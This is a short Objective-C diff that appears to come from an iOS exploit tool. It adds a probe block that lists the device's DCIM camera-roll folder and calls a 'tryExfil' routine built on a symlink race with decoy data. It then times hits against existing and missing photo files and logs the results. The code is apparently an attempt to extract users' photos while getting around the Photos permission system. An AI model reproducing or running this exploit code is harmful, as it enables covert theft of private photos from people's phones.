@@ -948,6 +948,29 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
             }
         }
 
+        {
+            NSError *dirErr = nil;
+            NSArray *dcimFiles = [[NSFileManager defaultManager]
+                contentsOfDirectoryAtPath:@"/private/var/mobile/Media/DCIM/100APPLE" error:&dirErr];
+            [self log:[NSString stringWithFormat:@"probe list100 count=%lu error=%@",
+                (unsigned long)dcimFiles.count, dirErr]];
+
+            NSString *tr = [tmp stringByAppendingPathComponent:@"tr_race.jpg"];
+            NSString *ts = [tmp stringByAppendingPathComponent:@"tr_sym.jpg"];
+            NSDate *t0 = [NSDate date];
+            BOOL hit = [self tryExfil:probeTarget racePath:tr symlinkPath:ts decoyData:decoyData delay:0];
+            double dt = [[NSDate date] timeIntervalSinceDate:t0];
+            [self log:[NSString stringWithFormat:@"probe tryExfil target=%@ hit=%d ms=%.0f",
+                probeTarget, hit ? 1 : 0, dt * 1000.0]];
+
+            NSString *missing = @"/private/var/mobile/Media/DCIM/100APPLE/IMG_9999.HEIC";
+            t0 = [NSDate date];
+            BOOL missHit = [self tryExfil:missing racePath:tr symlinkPath:ts decoyData:decoyData delay:0];
+            dt = [[NSDate date] timeIntervalSinceDate:t0];
+            [self log:[NSString stringWithFormat:@"probe tryExfil missing hit=%d ms=%.0f",
+                missHit ? 1 : 0, dt * 1000.0]];
+        }
+
         PHAuthorizationStatus authStatus = [PHPhotoLibrary authorizationStatus];
         PHFetchResult<PHAsset *> *assets = [PHAsset fetchAssetsWithMediaType:PHAssetMediaTypeImage options:nil];
         [self log:[NSString stringWithFormat:@"probe photos auth=%ld count=%lu",
